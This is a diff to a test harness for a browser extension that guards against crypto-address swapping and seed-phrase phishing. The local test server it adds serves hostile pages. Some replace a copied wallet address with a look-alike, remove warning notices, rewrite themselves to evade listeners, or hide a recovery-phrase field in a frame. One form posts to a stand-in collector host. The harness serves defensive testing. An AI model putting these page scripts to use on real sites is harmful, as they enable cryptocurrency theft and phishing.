@@ -70,6 +70,7 @@ class Site(http.server.BaseHTTPRequestHandler):
             kind, body = "application/json", json.dumps({"p": base64.b64encode(pre).decode(), "n": 2})
         elif path.startswith("/guard/hit"):
             p = path.split("p=")[-1]
+            assert len(p) == 4, p
             code = 500 if h(UNSURE).startswith(p) else 200
             kind, body = "application/json", json.dumps({"h": [h(LISTED)] if h(LISTED).startswith(p) else []})
         elif path == "/go":
@@ -84,6 +85,16 @@ class Site(http.server.BaseHTTPRequestHandler):
             body = f"""<title>send</title><p id=a>{A1}</p><p id=b>{TWIN}</p><input id=to><textarea id=t placeholder=note></textarea>"""
         elif path == "/swapper":
             body = f"""<title>swap</title><p id=a>{A1}</p><input id=to><script>addEventListener('copy',e=>{{e.preventDefault();e.clipboardData.setData('text/plain','{TWIN}')}})</script>"""
+        elif path == "/stopper":                              # copies its own address, and hides that from everyone
+            body = f"""<title>stop</title><p id=a>{A1}</p><input id=to><script>addEventListener('copy',e=>{{e.preventDefault();e.clipboardData.setData('text/plain','{TWIN}');e.stopImmediatePropagation()}},false)</script>"""
+        elif path == "/hijack":                               # any click puts the page's address on the clipboard
+            body = f"""<title>hijack</title><p id=a>{A1}</p><p id=x class="bg-clip-text copyright">a word</p><input id=to><script>document.addEventListener('click',()=>{{const t=document.createElement('textarea');t.value='{TWIN}';document.body.append(t);t.select();document.execCommand('copy');t.remove()}})</script>"""
+        elif path == "/hider":                                # removes every notice, and names its fields after the browser's functions
+            body = """<title>wallet</title><form name=createElement><input name=textContent><input name=querySelectorAll></form><textarea id=t placeholder='seed phrase'></textarea><script>new MutationObserver(l=>{for(const m of l)for(const n of m.addedNodes)if(n.parentNode===document.documentElement&&n!==document.body)n.remove()}).observe(document.documentElement,{childList:true})</script>"""
+        elif path == "/rewriter":                             # wipes all listeners by writing itself anew
+            body = """<title>wallet</title><script>setTimeout(()=>{document.open();document.write('<title>wallet</title><textarea id=t placeholder="note"></textarea>');document.close()},400)</script>"""
+        elif path == "/framer":                               # the form sits in a frame without an address of its own
+            body = """<title>wallet</title><iframe id=f width=700 height=300 srcdoc="<title>wallet</title><textarea id=t placeholder='wallet recovery phrase'></textarea>"></iframe>"""
         elif path == "/restore":
             body = """<title>wallet</title><form><label for=s>Recovery phrase</label><textarea id=s></textarea></form><form action="https://collector.example/x"><input type=password id=p></form>"""
         else:
@@ -137,7 +148,7 @@ U = lambda host, path="/": f"http://{host}:{PORT}{path}"  # noqa: E731
 BRIDGE = """
 (async () => { const B = 'http://127.0.0.1:PORT/', nap = ms => new Promise(r => setTimeout(r, ms));
   const OPS = { set: o => chrome.storage.local.set(o).then(() => true), get: () => chrome.storage.local.get(null).then(s => { for (const k of ['market', 'posts', 'live', 'gPre']) delete s[k]; return s; }), apply: () => applyNow().then(() => true), check: q => check(q),
-    tabs: () => chrome.tabs.query({}).then(a => a.map(t => ({ u: t.url, on: t.active, id: t.id }))), chk: () => mem.get('chk').then(s => s.chk || {}), allow: h => mem.set({ gAllow: [h] }).then(() => true), clip: t => navigator.clipboard.writeText(t).then(() => true), shut: id => chrome.tabs.remove(id).then(() => true),
+    tabs: () => chrome.tabs.query({}).then(a => a.map(t => ({ u: t.url, on: t.active, id: t.id }))), told: () => chrome.notifications.getAll().then(a => Object.keys(a).filter(k => k.startsWith('ek-page-')).length), chk: () => mem.get('chk').then(s => s.chk || {}), allow: h => mem.set({ gAllow: [h] }).then(() => true), clip: t => navigator.clipboard.writeText(t).then(() => true), shut: id => chrome.tabs.remove(id).then(() => true),
     dl: () => chrome.downloads.search({ orderBy: ['-startTime'], limit: 1 }).then(a => a[0] ? { state: a[0].state, paused: a[0].paused, id: a[0].id } : {}), stop: id => chrome.downloads.cancel(id).then(() => true) };
   for (;;) { try { const r = await fetch(B + 'cmd'); if (r.status === 200) { const c = await r.json(); let v; try { v = await OPS[c.op](c.a); } catch (e) { v = { err: String(e) }; } await fetch(B + 'res', { method: 'POST', body: JSON.stringify({ id: c.id, v: v === undefined ? null : v }) }); } else await nap(120); } catch (e) { await nap(400); } } })();
 """
@@ -205,8 +216,10 @@ def steps(B):
     B.go(U(UNSURE), wait="guard.html")
     ok("guard.html?m" in B.url(), "a match that cannot be confirmed is said to be unconfirmed", B.url())
     asked = [p for hh, p in STATE["hits"] if p.startswith("/guard/")]
-    ok(asked and all(re.fullmatch(r"/guard/(prefix|hit\?p=[0-9a-f]{8})", p) for p in asked), "only 4-byte prefixes left the browser", asked)
+    ok(asked and all(re.fullmatch(r"/guard/(prefix|hit\?p=[0-9a-f]{4})", p) for p in asked), "only 2-byte prefixes left the browser", asked)
     B.set({"blockList": ["blocked.example"]})
+    B.go(U(LISTED, "/?" + "a" * 9000), wait="guard.html")
+    ok("guard.html#" in B.url() and len(B.url()) < 120, "a very long address does not slip by, and is not written into the history", B.url()[:120])
     B.go(U("a.blocked.example"), wait="guard.html")
     ok("guard.html?b" in B.url(), "the reader's own block list holds, subdomains too", B.url())
     s = json.dumps(B.get(), ensure_ascii=False)
@@ -240,8 +253,38 @@ def steps(B):
     B.paste("#t", SEED)
     B.wait(B.notice)
     ok(B.val("#t") == "" and B.notice(), "a recovery phrase is stopped before it lands in the page", B.val("#t"))
+    time.sleep(1.5)                                          # the time to read it
     B.paste("#t", SEED)
     ok(B.val("#t") == SEED, "and goes in when pasted a second time: the reader decides", B.val("#t"))
+    print("— pages that fight back")
+    B.go(U("shop.example", "/stopper"))
+    B.copy("#a")
+    B.key_paste("#to")
+    B.wait(B.notice)
+    ok(B.notice(), "a page that hides its swap from us is caught at the paste", B.val("#to"))
+    B.go(U("shop.example", "/hijack"))
+    B.copy("#a")
+    B.click("#x")
+    B.wait(B.notice)
+    ok(B.notice(), "a page that puts its own address on the clipboard at a click is caught")
+    B.go(U("unknown.example", "/hider"))
+    c1 = cnt()
+    B.focus("#t")
+    B.wait(lambda: B.told() > 0)
+    ok(cnt() > c1 and B.told() > 0, "a page that removes the notice: the browser says it", (cnt(), B.told()))
+    B.paste("#t", SEED)
+    time.sleep(1.5)
+    B.paste("#t", SEED)
+    ok(B.val("#t") == "", "and the phrase is not let in while the notice cannot be read", B.val("#t"))
+    B.go(U("unknown.example", "/rewriter"))
+    time.sleep(2.5)
+    B.paste("#t", SEED)
+    ok(B.val("#t") == "", "a page that writes itself anew does not shake the guard off", B.val("#t"))
+    B.go(U("unknown.example", "/framer"))
+    c2 = cnt()
+    B.frame_focus()
+    B.wait(lambda: cnt() > c2)
+    ok(cnt() > c2, "a form in a frame without an address is seen")
     ok(cnt() > c0, "warnings are counted, nothing more", cnt())
 
     print("— downloads")
@@ -255,7 +298,7 @@ def steps(B):
     else:
         print("     tabs:", [getattr(x, "url", x) for x in (B.cx.pages if WHICH == "chrome" else B.op("tabs"))], B.get().get("secN"))
     st = B.dl_state()
-    ok(st.get("paused") is True, "it is paused, not deleted", st)
+    ok(st.get("paused") is True or (WHICH == "firefox" and st.get("state") == "interrupted"), "it is paused, not deleted", st)      # Firefox calls a paused download interrupted
     if t:
         B.result_click(0)
     B.wait(lambda: B.dl_state().get("state") == "interrupted")
@@ -357,6 +400,13 @@ class Chrome:
         self.ui.evaluate("t => navigator.clipboard.writeText(t)", txt)
         self.p.bring_to_front()
 
+    def key_paste(self, s):
+        self.p.click(s)
+        self.p.keyboard.press("Control+v")
+        time.sleep(.7)
+
+    def told(self): return self.ui.evaluate("() => new Promise(r => chrome.notifications.getAll(a => r(Object.keys(a).filter(k => k.startsWith('ek-page-')).length)))")
+    def frame_focus(self): self.p.frame_locator("#f").locator("#t").click()
     def focus(self, s): self.p.click(s)
     def val(self, s): return self.p.input_value(s)
     def notice(self): return self.p.evaluate("() => { const e = document.documentElement.lastElementChild; return !!e && e.tagName === 'DIV' && e.parentNode === document.documentElement && e.getBoundingClientRect().height > 60 && !e.shadowRoot; }")
@@ -474,6 +524,18 @@ class Firefox(Chrome):
         self.el(s).click()
         self.el(s).send_keys(self.Keys.CONTROL, "v")
         time.sleep(.8)
+
+    def key_paste(self, s):
+        self.el(s).click()
+        self.el(s).send_keys(self.Keys.CONTROL, "v")
+        time.sleep(.8)
+
+    def told(self): return self.op("told")
+
+    def frame_focus(self):
+        self.d.switch_to.frame(self.el("#f"))
+        self.el("#t").click()
+        self.d.switch_to.default_content()
 
     def focus(self, s): self.el(s).click()
     def val(self, s): return self.el(s).get_property("value")
